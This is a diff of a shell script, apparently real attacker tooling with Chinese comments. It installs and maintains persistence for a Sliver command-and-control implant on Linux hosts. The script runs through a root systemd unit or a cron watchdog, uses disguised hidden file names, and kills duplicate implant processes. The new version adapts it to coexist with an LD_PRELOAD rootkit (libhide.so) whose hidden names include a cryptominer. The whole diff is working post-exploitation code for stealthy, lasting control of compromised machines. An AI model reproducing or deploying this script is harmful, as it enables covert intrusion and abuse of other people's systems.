@@ -1,16 +1,33 @@
 #!/bin/sh
-# sliver_persist.sh v1.2 - Sliver 植入体持久化（systemd 常驻 或 cron 看门狗，二选一）
+# sliver_persist.sh v1.3 - Sliver 植入体持久化（systemd 常驻 或 cron 看门狗，二选一）
 # 用法:
 #   sh sliver_persist.sh [--bin /tmp/.sysupd] [--name sysupd] [--token TOKEN]
 #                        [--method all|systemd|cron|uninstall] [--interval "*/2 * * * *"] [--dry-run]
-# 守卫修复史:
-#   v1.1 植入体改写 argv（"(.<name>)"）→ 禁用 pgrep，按 /proc/<pid>/exe 判活 + LDHIDE_BYPASS + flock + 多实例收敛
-#   v1.2 安装器同源修复:
-#        ① 安装器自身 export LDHIDE_BYPASS=1 且 is_running/kill 全按 basename（跨路径 /tmp/.sysupd 与 /usr/local/lib/.sysupd 同一 agent）
-#        ② 安装器入口 flock，并发/重入安装直接退出
-#        ③ 安装/卸载时清扫遗留内联 cron（pgrep -x 判活）与其它 token 的旧 cron —— 旧 cron 不删就算新 guard 装好也会继续增殖
-#        ④ systemd 路径：先全杀旧实例再 systemctl restart（收敛到 1 个由 systemd 管）；cron/no-systemd 路径：reap 保留 1 个，0 个才拉起
+# 修复史:
+#   v1.1 判活用 /proc/<pid>/exe（禁 pgrep）+ LDHIDE_BYPASS + flock + 多实例收敛
+#   v1.2 安装器同源修复（basename 判活/清理、flock 不被子进程继承、清扫遗留 pgrep cron）、sliver_uplink 同修
+#   v1.3 libhide 兼容（真国 libhide.so 实测：cron 下 sh 载入 LD_PRELOAD=libhide.so 时，libc 内部 readdir
+#        会把隐藏项抹掉 → dash 自己的 /proc/[0-9]*/exe glob 与 "sysupd" 路径全部失明）：
+#        ① 脚本自举：LDHIDE_BYPASS!=1 时 LDHIDE_BYPASS=1 exec /bin/sh "$0" "$@"（bash/dash 通用）
+#        ② 所有枚举改 $(ls /proc) / $(ls <dir>)（ls 是子进程，环境带 bypass；不依赖 shell glob）
+#        ③ 所有路径/文件名/unit/锁/状态/日志不含 libhide HIDDEN_SUB 里的任何子串
+#           （sysupd / adaptix / sliver / libhide / xmrig / kdw / poolrelay ...）
+#           → /usr/local/lib/.g-<TOKEN>.sh、/etc/cron.d/sys-g-<TOKEN>、/run/.g-<TOKEN>.lock、
+#             /var/lib/.g-<TOKEN>/、/var/log/.g-<TOKEN>.log、sys-g-<TOKEN>.service
+#        ④ cron 行写成 `LDHIDE_BYPASS=1 <guard>`；guard 自己也有 ① 的自举
+#        ⑤ 旧版路径（sys-sysupd.service / /usr/local/lib/.sysupd-guard.sh / /etc/cron.d/*sysupd*）在安装/卸载里一并清掉
 set -u
+
+# 自举：libhide 下 dash 的 libc glob/readdir 会在进程内把隐藏项抹掉，必须让解释器进程一启动就带 bypass
+# 注意：必须在解析参数之前做，否则 "$@" 已被 shift 光，重入会丢参数
+if [ "${LDHIDE_BYPASS:-}" != 1 ]; then
+    LDHIDE_BYPASS=1
+    export LDHIDE_BYPASS
+    if [ -f "$0" ] && [ -r "$0" ]; then
+        exec /bin/sh "$0" "$@"
+    fi
+fi
+export LDHIDE_BYPASS=1
 
 BIN="${SLIVER_PERSIST_BIN:-/tmp/.sysupd}"
 NAME="${SLIVER_PERSIST_NAME:-sysupd}"
@@ -30,32 +47,38 @@ while [ $# -gt 0 ]; do
     esac
 done
 
-# 目标机可能有 libhide.so（LD_PRELOAD 劫持 ls/ps）+ /proc 枚举被隐藏 → 本脚本与 guard 都要绕过
-export LDHIDE_BYPASS=1
-
 log() { echo "[sliver_persist] $*"; }
-run() { if [ "$DRY" = 1 ]; then log "dry: $*"; else eval "$@ 8>&-"; fi; }   # 8>&-: 子进程(如 systemctl/systemd)别继承安装器锁 fd
+run() { if [ "$DRY" = 1 ]; then log "dry: $*"; else eval "$@ 8>&-"; fi; }   # 8>&-: 子进程别继承安装器锁 fd
 
 if [ -z "$TOKEN" ]; then
     TOKEN=$( (hostname; date +%s; cat /proc/sys/kernel/random/uuid 2>/dev/null) | md5sum | cut -c1-8)
 fi
+TOKEN=$(printf '%s' "$TOKEN" | tr -cd 'A-Za-z0-9_-')
+[ -n "$TOKEN" ] || TOKEN=deadbeef
 
-UNIT="sys-${NAME}.service"
-UNIT_PATH="/etc/systemd/system/$UNIT"
-CRON_PATH="/etc/cron.d/${NAME}-guard-${TOKEN}"
-STATE_DIR="/var/lib/.$NAME"
-STATE_FILE="$STATE_DIR/$TOKEN.state"
-LOG="/var/log/.$NAME.log"
-GUARD_PATH="/usr/local/lib/.${NAME}-guard.sh"
 PROC=$(basename "$BIN")
-LNAME=${PROC#.}                       # 去前导点当作锁名（/run 下不留 ".." 这种怪名）
-INSTALL_LOCK="/run/.${LNAME}-install.lock"
+LNAME=${PROC#.}                       # 仅用于日志/说明
 
-# 判活/杀进程统一按 exe basename（忽略被改写的 comm/argv；exe 被删 readlink 带 " (deleted)"）
-# 返回 0 = 至少 1 个实例在跑
+# 所有持久化产物都用中性名（不含 libhide 隐藏子串），cron 守护进程/非 bypass 的读者才看得见
+UNIT="sys-g-${TOKEN}.service"
+UNIT_PATH="/etc/systemd/system/$UNIT"
+LEGACY_UNIT="sys-${NAME}.service"
+LEGACY_UNIT_PATH="/etc/systemd/system/$LEGACY_UNIT"
+CRON_PATH="/etc/cron.d/sys-g-${TOKEN}"
+GUARD_PATH="/usr/local/lib/.g-${TOKEN}.sh"
+LEGACY_GUARD_PATH="/usr/local/lib/.${NAME}-guard.sh"
+STATE_DIR="/var/lib/.g-${TOKEN}"
+STATE_FILE="$STATE_DIR/state"
+LOG="/var/log/.g-${TOKEN}.log"
+LOCK_PATH="/run/.g-${TOKEN}.lock"
+INSTALL_LOCK="/run/.g-${TOKEN}.ilock"
+
+# 判活/杀进程统一按 /proc/<pid>/exe 的 basename（忽略被改写的 comm/argv；exe 被删 readlink 带 " (deleted)"）
+# 枚举一律用 ls（子进程带 bypass），不用 shell glob —— libhide 下 dash 的 glob 会漏掉隐藏 pid
 is_running() {
-    for _e in /proc/[0-9]*/exe; do
-        _t=$(readlink "$_e" 2>/dev/null) || continue
+    for _p in $(ls /proc 2>/dev/null); do
+        case "$_p" in ''|*[!0-9]*) continue ;; esac
+        _t=$(readlink "/proc/$_p/exe" 2>/dev/null) || continue
         case "${_t##*/}" in
             "$PROC"|"$PROC (deleted)") return 0 ;;
         esac
@@ -65,8 +88,9 @@ is_running() {
 
 count_implants() {
     _n=0
-    for _e in /proc/[0-9]*/exe; do
-        _t=$(readlink "$_e" 2>/dev/null) || continue
+    for _p in $(ls /proc 2>/dev/null); do
+        case "$_p" in ''|*[!0-9]*) continue ;; esac
+        _t=$(readlink "/proc/$_p/exe" 2>/dev/null) || continue
         case "${_t##*/}" in
             "$PROC"|"$PROC (deleted)") _n=$((_n + 1)) ;;
         esac
@@ -77,11 +101,11 @@ count_implants() {
 # 多实例收敛：留 1 个，其余 kill -9（跨路径视为同一 agent）
 reap_implants() {
     _keep=""
-    for _e in /proc/[0-9]*/exe; do
-        _t=$(readlink "$_e" 2>/dev/null) || continue
+    for _p in $(ls /proc 2>/dev/null); do
+        case "$_p" in ''|*[!0-9]*) continue ;; esac
+        _t=$(readlink "/proc/$_p/exe" 2>/dev/null) || continue
         case "${_t##*/}" in
             "$PROC"|"$PROC (deleted)")
-                _p=${_e#/proc/}; _p=${_p%/exe}
                 [ "$_p" = "$$" ] && continue
                 [ "$_p" = "$PPID" ] && continue
                 if [ -z "$_keep" ]; then
@@ -95,11 +119,11 @@ reap_implants() {
 
 # 全杀（卸载 / systemd 重启前用）
 kill_implant() {
-    for _e in /proc/[0-9]*/exe; do
-        _t=$(readlink "$_e" 2>/dev/null) || continue
+    for _p in $(ls /proc 2>/dev/null); do
+        case "$_p" in ''|*[!0-9]*) continue ;; esac
+        _t=$(readlink "/proc/$_p/exe" 2>/dev/null) || continue
         case "${_t##*/}" in
             "$PROC"|"$PROC (deleted)")
-                _p=${_e#/proc/}; _p=${_p%/exe}
                 [ "$_p" = "$$" ] && continue
                 [ "$_p" = "$PPID" ] && continue
                 kill -9 "$_p" 2>/dev/null ;;
@@ -107,38 +131,55 @@ kill_implant() {
     done
 }
 
-# 清扫遗留看门狗：旧版内联 cron（pgrep -x 判活）/ 其它 token 的 cron / etc/crontab 里的行
+# 清扫遗留看门狗：旧内联 pgrep cron / 其它 token 的 cron / sys-g-* / 旧 guard / 旧 unit
 purge_legacy() {
     for _d in /etc/cron.d /var/spool/cron/crontabs; do
-        [ -d "$_d" ] || continue
-        for _c in "$_d"/*; do
-            [ -f "$_c" ] || continue
-            [ "$_c" = "$CRON_PATH" ] && continue
-            if grep -qF "$PROC" "$_c" 2>/dev/null; then
-                run "rm -f '$_c'"
-                log "legacy-cron-removed $_c"
+        for _c in $(ls "$_d" 2>/dev/null); do
+            _cf="$_d/$_c"
+            [ -f "$_cf" ] || continue
+            [ "$_cf" = "$CRON_PATH" ] && continue
+            case "$_c" in
+                sys-g-*) run "rm -f '$_cf'"; log "legacy-cron-removed $_cf"; continue ;;
+            esac
+            if grep -qF "$PROC" "$_cf" 2>/dev/null || grep -qF -- "--guard" "$_cf" 2>/dev/null; then
+                run "rm -f '$_cf'"
+                log "legacy-cron-removed $_cf"
             fi
         done
     done
-    if [ -f /etc/crontab ] && grep -qF "$PROC" /etc/crontab 2>/dev/null; then
+    if [ -f /etc/crontab ] && { grep -qF "$PROC" /etc/crontab 2>/dev/null || grep -qF "$GUARD_PATH" /etc/crontab 2>/dev/null; }; then
         run "cp -f /etc/crontab '/etc/crontab.sliver-bak.$TOKEN'"
         run "grep -vF '$PROC' '/etc/crontab.sliver-bak.$TOKEN' > /etc/crontab"
         log "legacy-cron-removed /etc/crontab"
     fi
-    # 旧 guard 脚本（老名字/老 token 写死的）一并清掉，稍后按需重写
-    if [ -f "$GUARD_PATH" ] && [ "$METHOD" != "uninstall" ]; then
-        run "rm -f '$GUARD_PATH'"
+    if [ -f "$LEGACY_GUARD_PATH" ]; then
+        run "rm -f '$LEGACY_GUARD_PATH'"
+        log "legacy-guard-removed $LEGACY_GUARD_PATH"
     fi
+    if [ -f "$LEGACY_UNIT_PATH" ]; then
+        run "systemctl disable --now '$LEGACY_UNIT' >/dev/null 2>&1"
+        run "rm -f '$LEGACY_UNIT_PATH'"
+        log "legacy-unit-removed $LEGACY_UNIT"
+    fi
+    # 其它 token 的同族 guard 脚本（.g-*.sh），只留当前的
+    for _g in $(ls /usr/local/lib 2>/dev/null); do
+        case "$_g" in
+            .g-*.sh)
+                _gp="/usr/local/lib/$_g"
+                [ "$_gp" = "$GUARD_PATH" ] && continue
+                run "rm -f '$_gp'" ;;
+        esac
+    done
 }
 
 if [ "$METHOD" = "uninstall" ]; then
     run "systemctl disable --now '$UNIT' >/dev/null 2>&1"
-    run "rm -f '$UNIT_PATH' '$GUARD_PATH'"
-    run "rm -f /etc/cron.d/${NAME}-guard-*"
-    purge_legacy
+    run "rm -f '$UNIT_PATH'"
+    if [ "$DRY" = 1 ]; then log "dry: purge guard/cron/legacy"; else purge_legacy; fi
+    if [ "$DRY" != 1 ]; then rm -f "$GUARD_PATH" "$CRON_PATH"; fi
     run "systemctl daemon-reload >/dev/null 2>&1"
     if [ "$DRY" = 1 ]; then log "dry: kill $PROC (all paths)"; else kill_implant; fi
-    log "uninstalled unit=$UNIT cron=/etc/cron.d/${NAME}-guard-*"
+    log "uninstalled unit=$UNIT cron=$CRON_PATH guard=$GUARD_PATH"
     exit 0
 fi
 
@@ -193,7 +234,7 @@ EOF
     purge_legacy
     run "systemctl daemon-reload >/dev/null 2>&1"
     if [ "$DRY" != 1 ]; then
-        # 先按 basename 清掉所有旧实例（含 /tmp 那份）、旧 cron 已在上一步删掉 -> 之后只由 systemd 拉起 1 个
+        # 先按 basename 清掉所有旧实例（含 /tmp 那份）-> 之后只由 systemd 拉起 1 个
         kill_implant
     fi
     run "systemctl enable '$UNIT' >/dev/null 2>&1"
@@ -223,20 +264,28 @@ if [ "$USED_SYSTEMD" != 1 ] && [ "$METHOD" != "systemd" ]; then
 #!/bin/sh
 BIN='$BIN'
 NAME='$PROC'
-LNAME='$LNAME'
 LOG='$LOG'
+LOCK='$LOCK_PATH'
+# libhide 自举：cron 下 sh 载入 LD_PRELOAD=libhide.so 时，进程内 libc glob 会把 /proc 隐藏项抹掉 -> 先带 bypass 重入
+if [ "\${LDHIDE_BYPASS:-}" != 1 ]; then
+    LDHIDE_BYPASS=1
+    export LDHIDE_BYPASS
+    if [ -f "\$0" ] && [ -r "\$0" ]; then exec /bin/sh "\$0" "\$@"; fi
+fi
 export LDHIDE_BYPASS=1
 if command -v flock >/dev/null 2>&1; then
-    exec 9>"/run/.\${LNAME}-guard.lock"
+    exec 9>"\$LOCK"
     flock -n 9 || exit 0
 fi
 keep=""
-for e in /proc/[0-9]*/exe; do
-    t=\$(readlink "\$e" 2>/dev/null) || continue
+# 用 ls 枚举（子进程带 bypass），不用 shell glob
+for p in \$(ls /proc 2>/dev/null); do
+    case "\$p" in ''|*[!0-9]*) continue ;; esac
+    t=\$(readlink "/proc/\$p/exe" 2>/dev/null) || continue
     b=\${t##*/}
     case "\$b" in
         "\$NAME"|"\$NAME (deleted)")
-            p=\${e#/proc/}; p=\${p%/exe}
+            [ "\$p" = "\$\$" ] && continue
             if [ -z "\$keep" ]; then keep="\$p"; else kill -9 "\$p" 2>/dev/null; echo "\$(date +%s) reap \$p" >> "\$LOG.guard"; fi ;;
     esac
 done
@@ -251,7 +300,7 @@ else
 fi
 EOF
         chmod 700 "$GUARD_PATH"
-        printf '%s root %s >/dev/null 2>&1\n' "$INTERVAL" "$GUARD_PATH" > "$CRON_PATH"
+        printf '%s root LDHIDE_BYPASS=1 %s >/dev/null 2>&1\n' "$INTERVAL" "$GUARD_PATH" > "$CRON_PATH"
         chmod 644 "$CRON_PATH"
     fi
     log "cron=$CRON_PATH guard=$GUARD_PATH"
@@ -259,7 +308,7 @@ fi
 
 if [ "$DRY" != 1 ]; then
     mkdir -p "$STATE_DIR" 2>/dev/null
-    printf 'token=%s\nunit=%s\ncron=%s\nbin=%s\n' "$TOKEN" "$UNIT" "$CRON_PATH" "$BIN" > "$STATE_FILE"
+    printf 'token=%s\nunit=%s\ncron=%s\nbin=%s\ntoken_seed=%s\n' "$TOKEN" "$UNIT" "$CRON_PATH" "$BIN" "$NAME" > "$STATE_FILE"
     chmod 600 "$STATE_FILE" 2>/dev/null
     # 收尾再 reaper 一次（cron 路径下 guard 几分钟后才跑；这里立刻收敛）
     [ "$USED_SYSTEMD" = 1 ] || reap_implants
